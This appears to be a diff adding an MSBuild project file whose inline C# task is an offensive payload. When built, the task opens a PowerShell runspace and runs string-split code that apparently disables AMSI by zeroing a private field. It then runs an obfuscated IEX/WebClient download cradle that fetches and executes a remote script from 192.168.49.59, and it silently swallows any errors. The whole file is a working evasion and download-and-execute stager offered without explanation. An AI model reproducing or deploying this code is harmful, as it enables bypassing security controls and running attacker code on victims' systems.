@@ -1,0 +1,60 @@
+<Project ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <Target Name="Build">
+    <CLMBypassTask />
+  </Target>
+  <UsingTask TaskName="CLMBypassTask" TaskFactory="CodeTaskFactory"
+    AssemblyFile="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Microsoft.Build.Tasks.v4.0.dll">
+    <Task>
+      <Reference Include="System.Management.Automation" />
+      <Code Type="Class" Language="cs">
+<![CDATA[
+using System;
+using System.Management.Automation;
+using System.Management.Automation.Runspaces;
+using Microsoft.Build.Framework;
+using Microsoft.Build.Utilities;
+
+public class CLMBypassTask : Task
+{
+    public override bool Execute()
+    {
+        try
+        {
+            Runspace rs = RunspaceFactory.CreateRunspace();
+            rs.Open();
+
+            string a1 = "$t=[Ref].Assembly.GetTypes()|";
+            string a2 = "%{if($_.Name -like ('*iU' + 't*')){$_}};";
+            string a3 = "$f=$t.GetFields('NonPublic,Static')|";
+            string a4 = "?{$_.Name -like ('*Cont' + 'ext')};";
+            string a5 = "$f.SetValue($null,[IntPtr]::Zero)";
+
+            PowerShell p1 = PowerShell.Create();
+            p1.Runspace = rs;
+            p1.AddScript(a1 + a2 + a3 + a4 + a5);
+            p1.Invoke();
+            p1.Dispose();
+
+            string h = "192.168.49.59";
+            string u = "http://" + h + ":80/ps_runner_cradle.ps1";
+            string c1 = "I" + "EX((New-Object Net.";
+            string c2 = "WebCli" + "ent).Download" + "String('";
+            string c3 = "'))";
+
+            PowerShell p2 = PowerShell.Create();
+            p2.Runspace = rs;
+            p2.AddScript(c1 + c2 + u + c3);
+            p2.Invoke();
+            p2.Dispose();
+
+            rs.Close();
+        }
+        catch { }
+        return true;
+    }
+}
+]]>
+      </Code>
+    </Task>
+  </UsingTask>
+</Project>
